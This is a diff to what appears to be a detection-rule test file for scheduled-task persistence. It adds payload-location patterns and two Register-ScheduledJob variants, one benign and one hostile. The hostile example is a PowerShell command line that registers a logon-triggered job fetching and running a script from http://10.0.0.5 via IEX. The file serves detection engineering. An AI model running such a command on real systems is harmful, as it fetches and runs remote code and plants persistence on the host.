@@ -41,6 +41,8 @@ define:
   register: '(?:{i:Register-ScheduledTask}|{i:Set-ScheduledTask})'
   action: '{i:New-ScheduledTaskAction}'
   any: '[\s\S]*'
+  job: '{i:Register-ScheduledJob}'
+  payload: '(?:{i:$env:TEMP}|{i:$env:APPDATA}|{i:http://}|{i:https://}|[\\/](?:{i:AppData}|{i:ProgramData}|{i:Users}[\\/]{i:Public}|{i:Windows}[\\/]{i:Temp}|{i:Downloads})[\\/])'
 
 variants:
   - name: Task registered with an inline action
@@ -86,16 +88,35 @@ variants:
     expect: bypass
     why: >-
       Windows PowerShell's Register-ScheduledJob registers a job in Task Scheduler, under
-      Microsoft\Windows\PowerShell\ScheduledJobs [register-scheduledjob].
+      Microsoft\Windows\PowerShell\ScheduledJobs [register-scheduledjob]. Here the command line also names
+      a payload the rule already treats as suspicious: a temporary or user folder, or a URL.
     reason: The rule knows only the ScheduledTasks cmdlets.
     fix: Add Register-ScheduledJob to selection_register, for powershell.exe.
     sources: [register-scheduledjob]
     event:
       Image: '.*\\{i:powershell.exe}'
-      CommandLine: '{any}{i:Register-ScheduledJob}{any}'
+      CommandLine: '{any}(?:{job}{any}{payload}|{payload}{any}{job}){any}'
     examples:
       - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
         CommandLine: 'powershell.exe -c "Register-ScheduledJob -Name Updater -ScriptBlock { IEX (iwr http://10.0.0.5/a.ps1) } -Trigger (New-JobTrigger -AtLogOn)"'
+
+  - name: Register-ScheduledJob with no payload the rule names
+    expect: bypass
+    why: >-
+      The same cmdlet with a script block and no path or URL the rule reads as suspicious
+      [register-scheduledjob]: an administrator's maintenance job looks the same.
+    reason: The rule asks for a suspicious payload beside the cmdlet, and there is none here.
+    fix: >-
+      None as an alert: firing on every scheduled job would page on administration. The hunt
+      queries/hunts/powershell_scheduled_job_rarity ranks such command lines by how rarely the host and the
+      user have registered one before.
+    sources: [register-scheduledjob]
+    event:
+      Image: '.*\\{i:powershell.exe}'
+      CommandLine: {match: '{any}{job}{any}', not: '{any}{payload}{any}'}
+    examples:
+      - Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        CommandLine: 'powershell.exe -c "Register-ScheduledJob -Name Cleanup -ScriptBlock { Remove-Item C:\Logs\old -Recurse } -Trigger (New-JobTrigger -Daily -At 2am)"'
 
   - name: Task Scheduler COM object
     expect: bypass
